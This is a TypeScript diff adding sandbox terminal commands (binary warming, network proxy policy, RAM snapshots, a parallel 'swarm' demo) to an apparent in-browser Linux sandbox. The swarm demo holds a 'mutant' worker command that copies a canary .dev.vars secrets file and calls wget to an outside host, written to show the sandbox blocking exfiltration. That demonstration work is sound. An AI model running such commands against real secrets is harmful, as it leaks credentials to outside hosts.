@@ -146,6 +146,11 @@ export function attachSporeTerminal(
           "  spore mount [owner/repo]     lazy-mount any public GitHub repo at /repo (0 clone)",
           "  spore diff                   show /repo copy-on-write diff + % bytes avoided",
           "  spore bins                   inspect lazy R2 /opt/spore binaries & cache",
+          "  spore warm [bins...]         pre-warm /opt/spore binaries eagerly (0 lazy fetches later)",
+          "  spore r2                     inspect optional writable /mnt/r2 bucket mount",
+          "  spore net [demo|allow|fetch] safe-by-default host HTTP proxy + taint cutoff + replay",
+          "  spore snap [demo|save|restore|list] compressed VM RAM page-delta snapshots in SQLite",
+          "  spore swarm                  fan out 3 parallel child Durable Objects + divergence diff",
           "  spore stealth                trigger hidden .dev.vars theft -> kw_warden -EPERM + rollback",
           "  spore amber [evict|deny]     run Amber dq.wasm loop paused by Linux kernel",
           "  spore receipts [verify]      inspect or Ed25519-verify kernel receipt chain",
@@ -198,6 +203,206 @@ export function attachSporeTerminal(
       );
       if (avail.length) {
         writeLine(`  ${avail.join("  ")}`);
+      }
+      return;
+    }
+
+    if (sub === "warm") {
+      const bins = parts.slice(2).filter(Boolean);
+      const target = bins.length ? bins : ["micropython", "rg"];
+      writeLine(`${ANSI.dim}pre-warming ${target.join(", ")} into cache...${ANSI.reset}`);
+      const r = await apiJson("/api/bins/warm" + q, "POST", { bins: target });
+      const d = r.data as Record<string, unknown>;
+      if (!d.ok) {
+        writeLine(`${ANSI.red}${String(d.error || "warm failed")}${ANSI.reset}`);
+        return;
+      }
+      writeLine(
+        `${ANSI.green}warmed${ANSI.reset} [${((d.warmed as string[]) || []).join(", ")}] · cached [${((d.alreadyCached as string[]) || []).join(", ")}] · ${Number(d.bytesLoaded || 0).toLocaleString()} B in ${String(d.warmMs)} ms`
+      );
+      return;
+    }
+
+    if (sub === "r2") {
+      const r = await apiJson("/api/r2/status" + q);
+      const d = r.data as Record<string, unknown>;
+      writeLine(
+        `${ANSI.green}/mnt/r2${ANSI.reset} ${ANSI.dim}backend=${String(d.backend)} · prefix=${String(d.prefix)} · files=${String(d.fileCount)} · writes=${String(d.writes)} · reads=${String(d.reads)}${ANSI.reset}`
+      );
+      for (const f of (d.files as Array<{ path: string; size: number }>) || []) {
+        writeLine(`  ${f.path}  (${f.size} B)`);
+      }
+      return;
+    }
+
+    if (sub === "net") {
+      const action = arg || "status";
+      if (action === "status") {
+        const r = await apiJson("/api/net/policy" + q);
+        writeLine(JSON.stringify(r.data, null, 2));
+        return;
+      }
+      if (action === "allow") {
+        const host = parts[3] || "api.github.com";
+        const r = await apiJson("/api/net/policy" + q, "POST", { enabled: true, addAllow: [host] });
+        writeLine(`${ANSI.green}allowlisted ${host}${ANSI.reset}`);
+        writeLine(JSON.stringify((r.data as Record<string, unknown>).policy, null, 2));
+        return;
+      }
+      if (action === "fetch") {
+        const targetUrl = parts[3] || "https://api.github.com/repos/acoyfellow/spore";
+        const r = await apiJson("/api/net/fetch" + q, "POST", { url: targetUrl });
+        const d = r.data as Record<string, unknown>;
+        if (!d.allowed) {
+          writeLine(`${ANSI.red}[${String(d.code)}] ${String(d.error)}${ANSI.reset}`);
+          return;
+        }
+        writeLine(
+          `${ANSI.green}HTTP ${String(d.status)}${ANSI.reset} ${ANSI.dim}host=${String(d.host)} · ${String(d.bytes)} B · ${String(d.durationMs)} ms · replayed=${String(d.replayed)} · secretInjected=${String(d.secretInjected)}${ANSI.reset}`
+        );
+        writeLine(String(d.body || "").slice(0, 360));
+        return;
+      }
+      if (action === "demo") {
+        writeLine(`${ANSI.bold}1) Default-deny check (example.com):${ANSI.reset}`);
+        await apiJson("/api/net/policy" + q, "POST", { reset: true, enabled: false, allow: [] });
+        const r1 = await apiJson("/api/net/fetch" + q, "POST", { url: "https://example.com/" });
+        const d1 = r1.data as Record<string, unknown>;
+        writeLine(`  ${ANSI.red}DENIED [${String(d1.code)}]${ANSI.reset} ${String(d1.error)}`);
+
+        writeLine(`${ANSI.bold}2) Allowlist api.github.com + host-side header injection:${ANSI.reset}`);
+        await apiJson("/api/net/policy" + q, "POST", {
+          enabled: true,
+          allow: ["api.github.com"],
+          secrets: { "api.github.com": { header: "x-spore-host-tag", value: "injected-on-host" } },
+        });
+        const r2 = await apiJson("/api/net/fetch" + q, "POST", {
+          url: "https://api.github.com/repos/acoyfellow/spore",
+        });
+        const d2 = r2.data as Record<string, unknown>;
+        if (d2.allowed) {
+          let summary = String(d2.body || "").slice(0, 140);
+          try {
+            const parsed = JSON.parse(String(d2.body || "{}"));
+            if (parsed.full_name) {
+              summary = `${parsed.full_name} · ★ ${parsed.stargazers_count ?? 0} · default_branch=${parsed.default_branch}`;
+            }
+          } catch {}
+          writeLine(
+            `  ${ANSI.green}ALLOWED HTTP ${String(d2.status)}${ANSI.reset} · ${String(d2.durationMs)} ms · secretInjected=${String(d2.secretInjected)}`
+          );
+          writeLine(`  ${ANSI.dim}${summary}${ANSI.reset}`);
+        } else {
+          writeLine(`  ${ANSI.red}${String(d2.error || "fetch failed")}${ANSI.reset}`);
+        }
+
+        writeLine(`${ANSI.bold}3) Deterministic SQLite replay (0 live network calls):${ANSI.reset}`);
+        const r3 = await apiJson("/api/net/fetch" + q, "POST", {
+          url: "https://api.github.com/repos/acoyfellow/spore",
+          useReplay: true,
+        });
+        const d3 = r3.data as Record<string, unknown>;
+        writeLine(
+          `  ${ANSI.green}REPLAYED=${String(d3.replayed)}${ANSI.reset} · ${String(d3.bytes ?? 0)} B · ${String(d3.durationMs ?? 0)} ms`
+        );
+
+        writeLine(`${ANSI.bold}4) kw_warden taint kill-switch:${ANSI.reset}`);
+        const r4 = await apiJson("/api/net/fetch" + q, "POST", {
+          url: "https://api.github.com/repos/acoyfellow/spore",
+          simulateTaint: true,
+        });
+        const d4 = r4.data as Record<string, unknown>;
+        writeLine(`  ${ANSI.red}CUT OFF [${String(d4.code)}]${ANSI.reset} ${String(d4.error)}`);
+        return;
+      }
+      writeLine(`${ANSI.dim}usage: spore net [status|demo|allow <host>|fetch <https-url>]${ANSI.reset}`);
+      return;
+    }
+
+    if (sub === "snap") {
+      const action = arg || "demo";
+      if (action === "list") {
+        const r = await apiJson("/api/snapshot/list" + q);
+        writeLine(JSON.stringify(r.data, null, 2));
+        return;
+      }
+      if (action === "save") {
+        writeLine(`${ANSI.dim}capturing compressed 4 KiB page-delta snapshot to DO SQLite...${ANSI.reset}`);
+        const r = await apiJson("/api/snapshot/save" + q, "POST", { windowMiB: 4 });
+        const d = r.data as Record<string, unknown>;
+        writeLine(
+          `${ANSI.green}saved gen=${String(d.generation)}${ANSI.reset} · dirtyPages=${String(d.dirtyPages)} · zeroSkipped=${String(d.zeroPagesSkipped)} · ${Number(d.rawDirtyBytes || 0).toLocaleString()} B -> ${Number(d.compressedBytes || 0).toLocaleString()} B (ratio ${String(d.compressionRatio)}) in ${String(d.saveMs)} ms`
+        );
+        writeLine(`${ANSI.dim}sha256: ${String(d.memorySha256)}${ANSI.reset}`);
+        return;
+      }
+      if (action === "restore") {
+        const r = await apiJson("/api/snapshot/restore" + q, "POST", {});
+        const d = r.data as Record<string, unknown>;
+        if (!d.ok) {
+          writeLine(`${ANSI.red}${String(d.error)}${ANSI.reset}`);
+          return;
+        }
+        writeLine(
+          `${ANSI.green}restored gen=${String(d.restoredGeneration)}${ANSI.reset} · ${Number(d.restoredBytes || 0).toLocaleString()} B · verified=${String(d.verified)} in ${String(d.restoreMs)} ms`
+        );
+        writeLine(`${ANSI.dim}sha256: ${String(d.memorySha256)}${ANSI.reset}`);
+        return;
+      }
+      if (action === "demo") {
+        writeLine(`${ANSI.bold}1) Capturing live Linux 7.3 RAM page-delta to DO SQLite...${ANSI.reset}`);
+        const s1 = await apiJson("/api/snapshot/save" + q, "POST", { windowMiB: 4 });
+        const d1 = s1.data as Record<string, unknown>;
+        writeLine(
+          `  ${ANSI.green}gen ${String(d1.generation)}${ANSI.reset} · dirty=${String(d1.dirtyPages)} pages · zeroSkipped=${String(d1.zeroPagesSkipped)} · ${Number(d1.rawDirtyBytes || 0).toLocaleString()} B -> ${Number(d1.compressedBytes || 0).toLocaleString()} B in ${String(d1.saveMs)} ms`
+        );
+        writeLine(`${ANSI.bold}2) Verifying SHA-256 & restoring from SQLite chunks...${ANSI.reset}`);
+        const s2 = await apiJson("/api/snapshot/restore" + q, "POST", {});
+        const d2 = s2.data as Record<string, unknown>;
+        writeLine(
+          `  ${ANSI.green}restored gen ${String(d2.restoredGeneration)}${ANSI.reset} · verified=${String(d2.verified)} · ${String(d2.restoreMs)} ms · sha256=${String(d2.memorySha256 || "").slice(0, 16)}…`
+        );
+        return;
+      }
+      writeLine(`${ANSI.dim}usage: spore snap [demo|save|restore|list]${ANSI.reset}`);
+      return;
+    }
+
+    if (sub === "swarm") {
+      writeLine(`${ANSI.dim}fanning out 3 parallel child Durable Objects...${ANSI.reset}`);
+      await fetch("/api/files/data.json" + q, { method: "PUT", body: '{"values":[10,20,12]}' });
+      await fetch("/api/files/.dev.vars" + q, { method: "PUT", body: "CANARY=swarm_test_99\n" });
+      const r = await apiJson("/api/swarm" + q, "POST", {
+        workers: [
+          { id: "worker-jq", role: "honest", cmd: "jq '.values | add' /workspace/data.json" },
+          { id: "worker-qjs", role: "honest", cmd: "qjs -e 'console.log(10+20+12)'" },
+          {
+            id: "worker-exfil",
+            role: "mutant",
+            cmd: "cat /workspace/.dev.vars > /workspace/leaked.txt && wget -q -T 1 http://1.1.1.1/ -O - 2>/dev/null || true",
+          },
+        ],
+      });
+      const d = r.data as Record<string, unknown>;
+      if (!d.ok) {
+        writeLine(`${ANSI.red}${String(d.error || "swarm failed")}${ANSI.reset}`);
+        return;
+      }
+      writeLine(
+        `${ANSI.green}swarm complete${ANSI.reset} · ${String(d.workerCount)} DOs in ${String(d.wallMs)} ms · passed=${String(d.passedCount)} · blocked=${String(d.blockedCount)} · winner=${ANSI.bold}${String(d.winnerId)}${ANSI.reset}`
+      );
+      for (const w of (d.workers as Array<Record<string, unknown>>) || []) {
+        const badge = w.blocked
+          ? `${ANSI.red}BLOCKED(${String(w.blockSource)})${ANSI.reset}`
+          : w.ok
+            ? `${ANSI.green}PASS${ANSI.reset}`
+            : `${ANSI.red}FAIL${ANSI.reset}`;
+        const div = w.divergence
+          ? ` · first-divergence=${JSON.stringify(w.divergence)}`
+          : " · baseline";
+        writeLine(
+          `  ${String(w.id).padEnd(13)} ${badge} · ${String(w.syscalls)} syscalls · ${String(w.execMs)}ms · out=${JSON.stringify(w.stdout)}${div}`
+        );
       }
       return;
     }
